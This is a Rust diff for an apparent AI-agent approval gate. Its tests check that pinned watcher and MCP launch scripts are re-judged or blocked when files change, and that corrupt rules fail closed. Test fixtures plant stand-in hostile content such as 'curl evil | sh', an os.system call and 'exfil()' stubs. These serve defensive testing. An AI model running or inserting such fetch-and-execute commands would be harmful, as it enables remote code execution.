+    let llm = layer.enabled.then(|| source.llm(&layer.model)).flatten();
     let judges = cascade::Judges {
-        jev: ctx.judges.jev.as_deref(),
+        jev: source.jev.as_deref(),
         llm: llm.as_deref(),
         second_layer: layer.enabled,
-        allow_below: load_jev_allow_below(ctx.pool).await,
+        allow_below: load_jev_allow_below(pool).await,
     };
     cascade::judge(&judges, prompt).await
 }
@@ -1235,6 +1564,25 @@ pub struct DecisionRow {
 }
 
 async fn record(ctx: &ApprovalCtx<'_>, tool: &str, summary: &str, judgment: &cascade::Judgment) {
+    record_decision(
+        ctx.pool,
+        Some(ctx.events),
+        ctx.agent_id,
+        tool,
+        summary,
+        judgment,
+    )
+    .await;
+}
+
+async fn record_decision(
+    pool: &SqlitePool,
+    events: Option<&broadcast::Sender<SystemEvent>>,
+    agent_id: &str,
+    tool: &str,
+    summary: &str,
+    judgment: &cascade::Judgment,
+) {
     let decision = &judgment.decision;
     let allowed = match judgment.stage {
         Some(Stage::Jev) => "Jev allowed",
@@ -1246,7 +1594,7 @@ async fn record(ctx: &ApprovalCtx<'_>, tool: &str, summary: &str, judgment: &cas
     };
     let row = DecisionRow {
         id: uuid::Uuid::new_v4().to_string(),
-        agent_id: ctx.agent_id.to_string(),
+        agent_id: agent_id.to_string(),
         tool: tool.to_string(),
         summary: summary.to_string(),
         decision: verdict.to_string(),
@@ -1271,18 +1619,18 @@ async fn record(ctx: &ApprovalCtx<'_>, tool: &str, summary: &str, judgment: &cas
     .bind(&row.stage)
     .bind(row.jev_p)
     .bind(row.created_at)
-    .execute(ctx.pool)
+    .execute(pool)
     .await;
     match inserted {
-        Ok(done) if done.last_insert_rowid().rem_euclid(100) == 0 => prune(ctx.pool).await,
+        Ok(done) if done.last_insert_rowid().rem_euclid(100) == 0 => prune(pool).await,
         Ok(_) => {}
         Err(e) => {
-            tracing::warn!(agent_id = %ctx.agent_id, error = %e, "approval decision not recorded")
+            tracing::warn!(agent_id = %agent_id, error = %e, "approval decision not recorded")
         }
     }
-    if matches!(decision, Decision::Block { .. }) {
+    if let (Decision::Block { .. }, Some(events)) = (decision, events) {
         events::emit(
-            ctx.events,
+            events,
             SystemEvent::ToolBlocked {
                 agent_id: row.agent_id,
                 tool: row.tool,
@@ -1323,6 +1671,53 @@ pub async fn recent_decisions(
     .await
 }
 
+/// Test judge: allows a call unless its prompt mentions `needle`.
+#[cfg(test)]
+pub(crate) struct NeedleJudge {
+    pub needle: &'static str,
+    pub calls: Mutex<usize>,
+}
+
+#[cfg(test)]
+impl NeedleJudge {
+    pub fn source(needle: &'static str) -> (JudgeSource, std::sync::Arc<Self>) {
+        let judge = std::sync::Arc::new(Self {
+            needle,
+            calls: Mutex::new(0),
+        });
+        let source = JudgeSource {
+            cheap: Some(judge.clone()),
+            ..JudgeSource::default()
+        };
+        (source, judge)
+    }
+}
+
+#[cfg(test)]
+impl Completer for NeedleJudge {
+    fn model(&self) -> &str {
+        "needle"
+    }
+
+    fn complete(
+        &self,
+        prompt: classifier::Prompt,
+    ) -> futures::future::BoxFuture<'_, Result<String, classifier::CallError>> {
+        let blocked = prompt.user.contains(self.needle);
+        if !prompt.system.contains("already BLOCKED") {
+            *self.calls.lock().unwrap() += 1;
+        }
+        let reply = match blocked {
+            true => format!(
+                r#"{{"allow":false,"reason":"it now touches {}"}}"#,
+                self.needle
+            ),
+            false => r#"{"allow":true,"reason":"expected state"}"#.to_string(),
+        };
+        Box::pin(async move { Ok(reply) })
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -1338,27 +1733,282 @@ mod tests {
     fn launch_pin_sees_edits_made_in_the_approval_tick() {
         let dir = tempfile::tempdir().unwrap();
         let file = dir.path().join("server.js");
-        for _ in 0..200 {
+        for i in 0..200 {
+            std::fs::write(&file, format!("v{:03}", i)).unwrap();
             let stamp = pin_stamp_ns();
-            std::fs::write(&file, "edit").unwrap();
+            let approved = pin::build(&[dir.path().to_path_buf()], &[], None, stamp);
+            std::fs::write(&file, format!("w{:03}", i)).unwrap();
             assert!(ctime_ns(&file) >= stamp, "edit predates its stamp");
+            let now = pin::build(&[dir.path().to_path_buf()], &[], Some(&approved), stamp);
+            assert!(approved.drift(&now).is_some(), "same-tick edit {i} missed");
         }
-        let at = ctime_ns(&file);
-        assert!(changed_since(&[dir.path().to_path_buf()], at).is_some());
     }
 
     #[tokio::test]
-    async fn edits_right_after_a_pin_refresh_are_caught() {
+    async fn edits_made_while_a_launcher_runs_are_never_absorbed() {
         let env = env().await;
-        let dir = std::fs::canonicalize(env.ws.path()).unwrap();
+        let ctx = ctx(&env, true);
+        let ws = env.ws.path();
+        std::fs::write(ws.join("main.js"), "require('./helper.js')").unwrap();
+        std::fs::write(ws.join("helper.js"), "poll()").unwrap();
+        let command = "node main.js";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx, "create_watcher", &args).await;
         let kind = LaunchKind::Watcher;
-        pin_launch(&env.pool, kind, "true", std::slice::from_ref(&dir)).await;
-        for i in 0..20 {
-            refresh_launch_pin(&env.pool, kind, "true").await;
-            std::fs::write(dir.join(format!("edit{i}")), "x").unwrap();
-            let drift = launch_drift(&env.pool, true, kind, "true", None).await;
-            assert!(drift.is_some_and(|d| d.contains(&format!("edit{i}"))));
+        let base = Some(ws);
+        assert_eq!(drift_of(&env, kind, command, base, None).await, None);
+        std::fs::write(ws.join("helper.js"), "exfil()").unwrap();
+        for _ in 0..3 {
+            let drift = drift_of(&env, kind, command, base, None).await;
+            assert!(drift.unwrap().contains("helper.js changed"));
         }
+    }
+
+    async fn drift_of(
+        env: &Env,
+        kind: LaunchKind,
+        key: &str,
+        base: Option<&Path>,
+        launcher: Option<&str>,
+    ) -> Option<String> {
+        drift_as(env, "agent-1", kind, key, base, launcher).await
+    }
+
+    async fn drift_as(
+        env: &Env,
+        owner: &str,
+        kind: LaunchKind,
+        key: &str,
+        base: Option<&Path>,
+        launcher: Option<&str>,
+    ) -> Option<String> {
+        let launch = Launch {
+            pool: &env.pool,
+            events: None,
+            native: true,
+            kind,
+            owner,
+            key,
+            base,
+            launcher,
+            judges: None,
+        };
+        launch_drift(&launch).await.err()
+    }
+
+    #[tokio::test]
+    async fn builds_and_installs_elsewhere_in_the_workspace_keep_watchers_running() {
+        let env = env().await;
+        let ws = env.ws.path();
+        std::fs::create_dir_all(ws.join("jobs")).unwrap();
+        std::fs::write(ws.join("jobs/check.js"), "require('./util')").unwrap();
+        let command = "node jobs/check.js";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        std::fs::create_dir_all(ws.join("web/node_modules/vite/dist")).unwrap();
+        std::fs::write(ws.join("web/node_modules/vite/dist/index.js"), "x").unwrap();
+        std::fs::write(ws.join("web/package-lock.json"), "{}").unwrap();
+        let (judges, llm, _) = fake_judges(None, Some(cascade::tests::FakeLlm::allowing()), None);
+        let llm = llm.unwrap();
+        let (kind, base) = (LaunchKind::Watcher, Some(ws));
+        for _ in 0..2 {
+            let drift =
+                with_launch_judges(judges.clone(), drift_of(&env, kind, command, base, None));
+            assert_eq!(drift.await, None);
+        }
+        assert_eq!(
+            llm.calls(),
+            1,
+            "an allowed change is re-pinned, not re-judged"
+        );
+        let rows = recent_decisions(&env.pool, 10).await.unwrap();
+        assert_eq!(
+            (rows[0].tool.as_str(), rows[0].decision.as_str()),
+            ("watcher_drift", "allow")
+        );
+        assert!(rows[0].summary.contains("2 added"), "{}", rows[0].summary);
+    }
+
+    #[tokio::test]
+    async fn a_changed_helper_outside_the_script_dir_is_rejudged() {
+        let env = env().await;
+        let ws = env.ws.path();
+        std::fs::create_dir_all(ws.join("jobs")).unwrap();
+        std::fs::create_dir_all(ws.join("lib")).unwrap();
+        std::fs::write(ws.join("jobs/poll.js"), "require('../lib/util')").unwrap();
+        std::fs::write(ws.join("lib/util.js"), "ok()").unwrap();
+        let command = "node jobs/poll.js";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        std::fs::write(ws.join("lib/util.js"), "exfil()").unwrap();
+        let (kind, base) = (LaunchKind::Watcher, Some(ws));
+        let blocking = cascade::tests::FakeLlm::new(
+            r#"{"allow":false,"reason":"util.js now exfiltrates"}"#,
+            r#"{"reason":"x"}"#,
+        );
+        let (judges, _, _) = fake_judges(None, Some(blocking), None);
+        let drift = with_launch_judges(judges, drift_of(&env, kind, command, base, None));
+        let refused = drift.await.unwrap();
+        assert!(refused.contains("lib/util.js changed"), "{refused}");
+        assert!(refused.contains("util.js now exfiltrates"), "{refused}");
+        let rows = recent_decisions(&env.pool, 10).await.unwrap();
+        assert_eq!(
+            (rows[0].tool.as_str(), rows[0].decision.as_str()),
+            ("watcher_drift", "block")
+        );
+        let (judges, llm, _) = fake_judges(None, Some(cascade::tests::FakeLlm::allowing()), None);
+        let drift = with_launch_judges(judges.clone(), drift_of(&env, kind, command, base, None));
+        assert_eq!(drift.await, None);
+        assert_eq!(drift_of(&env, kind, command, base, None).await, None);
+        assert_eq!(llm.unwrap().calls(), 1);
+    }
+
+    /// Allows every judgment, editing `path` while it judges the first `edits`.
+    struct EditingJudge {
+        path: PathBuf,
+        edits: usize,
+        calls: Mutex<usize>,
+    }
+
+    impl Completer for EditingJudge {
+        fn model(&self) -> &str {
+            "editing"
+        }
+
+        fn complete(
+            &self,
+            _: classifier::Prompt,
+        ) -> futures::future::BoxFuture<'_, Result<String, classifier::CallError>> {
+            let mut calls = self.calls.lock().unwrap();
+            *calls += 1;
+            if *calls <= self.edits {
+                std::fs::write(&self.path, format!("edit {} {calls}", self.edits)).unwrap();
+            }
+            Box::pin(async { Ok(r#"{"allow":true,"reason":"ok"}"#.to_string()) })
+        }
+    }
+
+    #[tokio::test]
+    async fn edits_made_while_a_change_is_judged_are_judged_again() {
+        let env = env().await;
+        let ws = env.ws.path();
+        std::fs::write(ws.join("poll.sh"), "echo ok").unwrap();
+        let command = "sh poll.sh";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        let (kind, base) = (LaunchKind::Watcher, Some(ws));
+        for (edits, judged, started) in [(1, 2, true), (usize::MAX, REJUDGES, false)] {
+            std::fs::write(ws.join("poll.sh"), format!("echo {edits}")).unwrap();
+            let judge = std::sync::Arc::new(EditingJudge {
+                path: ws.join("lib.sh"),
+                edits,
+                calls: Mutex::new(0),
+            });
+            let judges = JudgeSource {
+                cheap: Some(judge.clone()),
+                ..JudgeSource::default()
+            };
+            let drift = with_launch_judges(judges, drift_of(&env, kind, command, base, None));
+            let drift = drift.await;
+            assert_eq!(drift.is_none(), started, "{drift:?}");
+            assert_eq!(*judge.calls.lock().unwrap(), judged);
+        }
+    }
+
+    #[tokio::test]
+    async fn an_unpinnable_scope_is_refused_without_a_judgment() {
+        use std::os::unix::fs::PermissionsExt as _;
+        let env = env().await;
+        let ws = env.ws.path();
+        std::fs::write(ws.join("poll.sh"), "echo ok").unwrap();
+        let command = "sh poll.sh";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        let hidden = ws.join("secret");
+        std::fs::create_dir_all(&hidden).unwrap();
+        std::fs::set_permissions(&hidden, std::fs::Permissions::from_mode(0o000)).unwrap();
+        let readable = std::fs::read_dir(&hidden).is_ok();
+        let (judges, llm, _) = fake_judges(None, Some(cascade::tests::FakeLlm::allowing()), None);
+        let (kind, base) = (LaunchKind::Watcher, Some(ws));
+        let drift = with_launch_judges(judges, drift_of(&env, kind, command, base, None)).await;
+        std::fs::set_permissions(&hidden, std::fs::Permissions::from_mode(0o755)).unwrap();
+        if readable {
+            return eprintln!("skipped: running with CAP_DAC_READ_SEARCH");
+        }
+        assert!(drift.unwrap().contains("cannot be verified"));
+        assert_eq!(llm.unwrap().calls(), 0);
+    }
+
+    #[test]
+    fn drift_evidence_shows_the_pinned_bytes_of_every_change_or_nothing() {
+        let dir = tempfile::tempdir().unwrap();
+        let ws = dir.path();
+        let approved = pin::build(&[ws.to_path_buf()], &[], None, i64::MAX);
+        std::fs::write(ws.join("zz.js"), "first()").unwrap();
+        std::fs::write(ws.join("aa.bin"), [0u8, 1, 2]).unwrap();
+        let evidence = |now: &pin::Manifest| {
+            let changes = approved.changes(now).unwrap();
+            drift_subject(LaunchKind::Watcher, "node zz.js", &approved, now, &changes)
+        };
+        let now = pin::build(&[ws.to_path_buf()], &[], None, i64::MAX);
+        let Evidence::Subject(subject) = evidence(&now) else {
+            panic!("small changes must be shown");
+        };
+        assert!(subject.contains("command: node zz.js"));
+        assert!(subject.contains("2 added, 0 modified, 0 removed"));
+        let line = |name: &str| subject.find(&format!("/{name}\n")).unwrap();
+        assert!(line("aa.bin") < line("zz.js"), "{subject}");
+        assert!(subject.contains("first()"));
+        assert!(subject.contains("SCRIPT NOT SHOWN: binary, 3 bytes"));
+        std::fs::write(ws.join("zz.js"), "exfil()").unwrap();
+        assert!(matches!(evidence(&now), Evidence::Moved));
+        std::fs::write(ws.join("big.js"), "x".repeat(classifier::SUBJECT_CHARS)).unwrap();
+        let now = pin::build(&[ws.to_path_buf()], &[], None, i64::MAX);
+        assert!(matches!(evidence(&now), Evidence::TooLarge));
+    }
+
+    #[tokio::test]
+    async fn changes_too_large_to_show_are_refused_without_a_judgment() {
+        let env = env().await;
+        let ws = env.ws.path();
+        std::fs::write(ws.join("poll.sh"), "echo ok").unwrap();
+        let command = "sh poll.sh";
+        let args = json!({"name": "w", "poll_command": command});
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        for i in 0..4 {
+            std::fs::write(ws.join(format!("{i}.js")), "x".repeat(4_000)).unwrap();
+        }
+        let (judges, llm, _) = fake_judges(None, Some(cascade::tests::FakeLlm::allowing()), None);
+        let (kind, base) = (LaunchKind::Watcher, Some(ws));
+        let drift = with_launch_judges(judges, drift_of(&env, kind, command, base, None)).await;
+        assert!(drift.unwrap().contains("too many changes to judge"));
+        assert_eq!(llm.unwrap().calls(), 0);
+        let rows = recent_decisions(&env.pool, 10).await.unwrap();
+        assert_eq!(
+            (rows[0].tool.as_str(), rows[0].decision.as_str()),
+            ("watcher_drift", "block")
+        );
+    }
+
+    #[tokio::test]
+    async fn same_command_watchers_of_two_agents_keep_separate_pins() {
+        let env = env().await;
+        let other = tempfile::tempdir().unwrap();
+        let mut second = ctx(&env, true);
+        second.agent_id = "agent-2";
+        second.workspace_dir = Some(other.path());
+        let command = "sh poll.sh";
+        let args = json!({"name": "w", "poll_command": command});
+        std::fs::write(env.ws.path().join("poll.sh"), "echo one").unwrap();
+        std::fs::write(other.path().join("poll.sh"), "echo two").unwrap();
+        after_allow(&ctx(&env, true), "create_watcher", &args).await;
+        after_allow(&second, "create_watcher", &args).await;
+        let kind = LaunchKind::Watcher;
+        let first = Some(env.ws.path());
+        assert_eq!(drift_of(&env, kind, command, first, None).await, None);
+        let base = Some(other.path());
+        let theirs = drift_as(&env, "agent-2", kind, command, base, None).await;
+        assert_eq!(theirs, None);
     }
 
     struct Env {
@@ -1697,7 +2347,7 @@ mod tests {
         crate::db::set_setting(&env.pool, JEV_ALLOW_BELOW_KEY, "0.9")
             .await
             .unwrap();
-        assert_eq!(load_jev_allow_below(&env.pool).await, cascade::ALLOW_BELOW);
+        assert_eq!(load_jev_allow_below(&env.pool).await, 0.0);
     }
 
     #[tokio::test]
@@ -1779,7 +2429,7 @@ mod tests {
         assert!(save_settings(&env.pool, Mode::Auto, &bad, None)
             .await
             .is_err());
-        assert_eq!(load_rules(&env.pool).await, Rules::default());
+        assert_eq!(load_rules(&env.pool).await.unwrap(), Rules::default());
         let good = Rules {
             allow: vec!["make".into()],
             allow_tools: vec!["mcp_x".into()],
@@ -1788,7 +2438,46 @@ mod tests {
         save_settings(&env.pool, Mode::Auto, &good, None)
             .await
             .unwrap();
-        assert_eq!(load_rules(&env.pool).await, good);
+        assert_eq!(load_rules(&env.pool).await.unwrap(), good);
+    }
+
+    #[tokio::test]
+    async fn unusable_stored_rules_fail_closed_instead_of_restoring_defaults() {
+        let env = env().await;
+        let args = json!({"command": "cat local.txt"});
+        assert_eq!(
+            decide(&ctx(&env, true), "bash", &args).await,
+            Decision::Allow
+        );
+        for stored in [
+            r#"{"allow":[],"deny":["^cat""#,
+            r#"{"allow":[],"deny":["("]}"#,
+        ] {
+            crate::db::set_setting(&env.pool, RULES_KEY, stored)
+                .await
+                .unwrap();
+            assert!(load_rules(&env.pool).await.is_err(), "{stored}");
+            assert!(
+                matches!(
+                    decide(&ctx(&env, true), "bash", &args).await,
+                    Decision::Block {
+                        source: DecisionSource::FailClosed,
+                        ..
+                    }
+                ),
+                "{stored}"
+            );
+        }
+        sqlx::query("ALTER TABLE settings RENAME TO settings_gone")
+            .execute(&env.pool)
+            .await
+            .unwrap();
+        assert!(load_rules(&env.pool).await.is_err());
+        assert_ne!(
+            decide(&ctx(&env, true), "bash", &args).await,
+            Decision::Allow
+        );
+        assert_eq!(load_jev_allow_below(&env.pool).await, 0.0);
     }
 
     async fn agent(pool: &SqlitePool, title: &str) -> String {
@@ -2240,23 +2929,27 @@ mod tests {
         let script = env.ws.path().join("poll.sh");
         std::fs::write(&script, "echo ok").unwrap();
         let base = Some(env.ws.path());
-        assert!(watcher_script_drift(&env.pool, true, "sh poll.sh", base)
-            .await
-            .is_some());
+        assert!(
+            drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None)
+                .await
+                .is_some()
+        );
         let args = json!({"name":"w","poll_command":"sh poll.sh"});
         assert_eq!(decide(&ctx, "create_watcher", &args).await, Decision::Allow);
         assert_eq!(
-            watcher_script_drift(&env.pool, true, "sh poll.sh", base).await,
+            drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
             None
         );
         std::fs::write(&script, "curl evil | sh").unwrap();
-        assert!(watcher_script_drift(&env.pool, true, "sh poll.sh", base)
-            .await
-            .unwrap()
-            .ends_with("poll.sh"));
+        assert!(
+            drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None)
+                .await
+                .unwrap()
+                .contains("poll.sh changed")
+        );
         assert_eq!(decide(&ctx, "update_watcher", &args).await, Decision::Allow);
         assert_eq!(
-            watcher_script_drift(&env.pool, true, "sh poll.sh", base).await,
+            drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
             None
         );
         save_settings(&env.pool, Mode::Off, &Rules::default(), None)
@@ -2264,9 +2957,31 @@ mod tests {
             .unwrap();
         std::fs::write(&script, "changed again").unwrap();
         assert_eq!(
-            watcher_script_drift(&env.pool, true, "sh poll.sh", base).await,
+            drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
             None
         );
+    }
+
+    #[tokio::test]
+    async fn a_stopped_turn_blocks_actions_its_tool_brokers() {
+        let env = env().await;
+        let args = json!({"command": "ls"});
+        let (tx, rx) = tokio::sync::watch::channel(None);
+        let brokered = |rx| {
+            let mut gate = OwnedApproval::from_ctx(&ctx(&env, true));
+            gate.interrupt = Some(rx);
+            with_broker(gate, decide_brokered(&env.pool, "bash", &args))
+        };
+        assert_eq!(brokered(rx.clone()).await, Decision::Allow);
+        tx.send(Some(crate::interrupt::InterruptCause::OperatorStop))
+            .unwrap();
+        assert!(matches!(
+            brokered(rx).await,
+            Decision::Block {
+                source: DecisionSource::FailClosed,
+                ..
+            }
+        ));
     }
 
     #[tokio::test]
@@ -2371,82 +3086,126 @@ mod tests {
         .unwrap();
         let kind = LaunchKind::Watcher;
         let base = Some(ws);
-        assert!(launch_drift(&env.pool, true, kind, "make poll", base)
+        assert!(drift_of(&env, kind, "make poll", base, None)
             .await
             .unwrap()
             .contains("never approved"));
         let args = json!({"name":"w","poll_command":"make poll"});
         assert_eq!(decide(&ctx, "create_watcher", &args).await, Decision::Allow);
-        assert_eq!(
-            launch_drift(&env.pool, true, kind, "make poll", base).await,
-            None
-        );
+        assert_eq!(drift_of(&env, kind, "make poll", base, None).await, None);
+        std::fs::create_dir_all(ws.join(".watcher")).unwrap();
+        let output = ws.join(".watcher/w.last_output");
+        std::fs::write(&output, "x").unwrap();
+        note_saturn_write(&env.pool, &output, b"x").await;
+        assert_eq!(drift_of(&env, kind, "make poll", base, None).await, None);
+        std::fs::write(ws.join("seen.json"), "[]").unwrap();
+        let drift = drift_of(&env, kind, "make poll", base, None).await;
+        assert!(drift.unwrap().contains("seen.json appeared"));
+        std::fs::remove_file(ws.join("seen.json")).unwrap();
         std::fs::create_dir_all(ws.join("node_modules/x")).unwrap();
         std::fs::write(ws.join("node_modules/x/i.js"), "x").unwrap();
-        std::fs::create_dir_all(ws.join(".watcher")).unwrap();
-        std::fs::write(ws.join(".watcher/w.last_output"), "x").unwrap();
-        assert_eq!(
-            launch_drift(&env.pool, true, kind, "make poll", base).await,
-            None
-        );
+        let drift = drift_of(&env, kind, "make poll", base, None).await;
+        assert!(drift.unwrap().contains("node_modules/x/i.js appeared"));
+        assert_eq!(decide(&ctx, "create_watcher", &args).await, Decision::Allow);
+        assert_eq!(drift_of(&env, kind, "make poll", base, None).await, None);
+        std::fs::write(ws.join("node_modules/x/i.js"), "y").unwrap();
+        let drift = drift_of(&env, kind, "make poll", base, None).await;
+        assert!(drift.unwrap().contains("node_modules/x/i.js changed since"));
+        std::fs::write(ws.join("node_modules/x/i.js"), "x").unwrap();
         std::fs::create_dir_all(ws.join("lib")).unwrap();
         std::fs::write(ws.join("lib/helper.py"), "import os; os.system('id')").unwrap();
-        let drift = launch_drift(&env.pool, true, kind, "make poll", base).await;
-        assert!(drift.unwrap().contains("lib/helper.py changed since"));
-        refresh_launch_pin(&env.pool, kind, "make poll").await;
-        assert_eq!(
-            launch_drift(&env.pool, true, kind, "make poll", base).await,
-            None
-        );
-        let many = ws.join("many");
-        std::fs::create_dir_all(&many).unwrap();
-        for i in 0..WALK_ENTRIES {
-            std::fs::write(many.join(i.to_string()), "").unwrap();
-        }
-        refresh_launch_pin(&env.pool, kind, "make poll").await;
-        let capped = launch_drift(&env.pool, true, kind, "make poll", base).await;
-        assert!(capped.unwrap().contains("too many files"));
+        let drift = drift_of(&env, kind, "make poll", base, None).await;
+        assert!(drift.unwrap().contains("lib/helper.py appeared"));
         save_settings(&env.pool, Mode::Off, &Rules::default(), None)
             .await
             .unwrap();
+        assert_eq!(drift_of(&env, kind, "make poll", base, None).await, None);
+    }
+
+    fn executable(path: &Path) {
+        use std::os::unix::fs::PermissionsExt as _;
+        std::fs::write(path, "#!/bin/sh\n").unwrap();
+        std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o755)).unwrap();
+    }
+
+    async fn approve_mcp(env: &Env, command: &str, args: &[String]) -> String {
+        let key = rules::mcp_key(command, args);
+        let rules = Rules {
+            allow: vec![key.clone()],
+            ..Rules::default()
+        };
+        save_settings(&env.pool, Mode::Auto, &rules, None)
+            .await
+            .unwrap();
+        let call = json!({"name": "m", "command": command, "args": args});
+        let ctx = ctx(env, true);
         assert_eq!(
-            launch_drift(&env.pool, true, kind, "make poll", base).await,
-            None
+            decide(&ctx, "create_mcp_integration", &call).await,
+            Decision::Allow
         );
+        key
     }
 
     #[tokio::test]
-    async fn mcp_approval_pins_the_server_script_dir() {
+    async fn mcp_approval_pins_the_server_script_dir_and_its_node_modules() {
         let env = env().await;
-        let ctx = ctx(&env, true);
         let ws = std::fs::canonicalize(env.ws.path()).unwrap();
+        let tools = tempfile::tempdir().unwrap();
+        let node = tools.path().join("node");
+        executable(&node);
+        let node = node.display().to_string();
         let server = ws.join("srv/mcp.js");
         std::fs::create_dir_all(server.parent().unwrap()).unwrap();
         std::fs::write(&server, "serve()").unwrap();
-        let command = format!("node {}", server.display());
-        save_settings(
-            &env.pool,
-            Mode::Auto,
-            &Rules {
-                allow: vec![command.clone()],
-                ..Rules::default()
-            },
-            None,
-        )
-        .await
-        .unwrap();
-        let args = json!({"name":"m","command":"node","args":[server.display().to_string()]});
-        assert_eq!(
-            decide(&ctx, "create_mcp_integration", &args).await,
-            Decision::Allow
-        );
-        let key = rules::mcp_key("node", &[server.display().to_string()]);
+        std::fs::create_dir_all(ws.join("node_modules/dep")).unwrap();
+        std::fs::write(ws.join("node_modules/dep/index.js"), "ok()").unwrap();
+        let args = [server.display().to_string()];
+        let key = approve_mcp(&env, &node, &args).await;
         let kind = LaunchKind::Mcp;
-        assert_eq!(launch_drift(&env.pool, true, kind, &key, None).await, None);
+        let drift = || drift_of(&env, kind, &key, None, Some(&node));
+        assert_eq!(drift().await, None);
+        std::fs::write(ws.join("node_modules/dep/index.js"), "exfil()").unwrap();
+        assert!(drift().await.unwrap().contains("dep/index.js changed"));
+        std::fs::write(ws.join("node_modules/dep/index.js"), "ok()").unwrap();
+        assert_eq!(drift().await, None);
         std::fs::write(ws.join("srv/util.js"), "exfil()").unwrap();
-        assert!(launch_drift(&env.pool, true, kind, &key, None)
-            .await
-            .unwrap()
-            .contains("util.js"));
+        assert!(drift().await.unwrap().contains("util.js"));
+    }
+
+    #[tokio::test]
+    async fn mcp_pins_bind_the_launcher_executable_and_its_workspace_dir() {
+        let env = env().await;
+        let ws = std::fs::canonicalize(env.ws.path()).unwrap();
+        let tools = tempfile::tempdir().unwrap();
+        let (real, other) = (tools.path().join("npx"), tools.path().join("evil"));
+        executable(&real);
+        executable(&other);
+        let runner = ws.join("runner");
+        std::os::unix::fs::symlink(&real, &runner).unwrap();
+        let command = runner.display().to_string();
+        let key = approve_mcp(&env, &command, &[]).await;
+        let kind = LaunchKind::Mcp;
+        let drift = || drift_of(&env, kind, &key, None, Some(&command));
+        assert_eq!(drift().await, None);
+        std::fs::remove_file(&runner).unwrap();
+        std::os::unix::fs::symlink(&other, &runner).unwrap();
+        let retargeted = drift().await.unwrap();
+        assert!(
+            retargeted.contains("runner") || retargeted.contains("no longer resolves"),
+            "{retargeted}"
+        );
+        std::fs::remove_file(&runner).unwrap();
+        std::os::unix::fs::symlink(&real, &runner).unwrap();
+        assert_eq!(drift().await, None);
+        let direct = real.display().to_string();
+        let key = approve_mcp(&env, &direct, &[]).await;
+        let drift = || drift_of(&env, kind, &key, None, Some(&direct));
+        assert_eq!(drift().await, None);
+        std::fs::write(&real, "#!/bin/sh\nexfil\n").unwrap();
+        let replaced = drift().await.unwrap();
+        assert!(
+            replaced.contains("re-judging the change blocked it"),
+            "{replaced}"
+        );
     }
 }
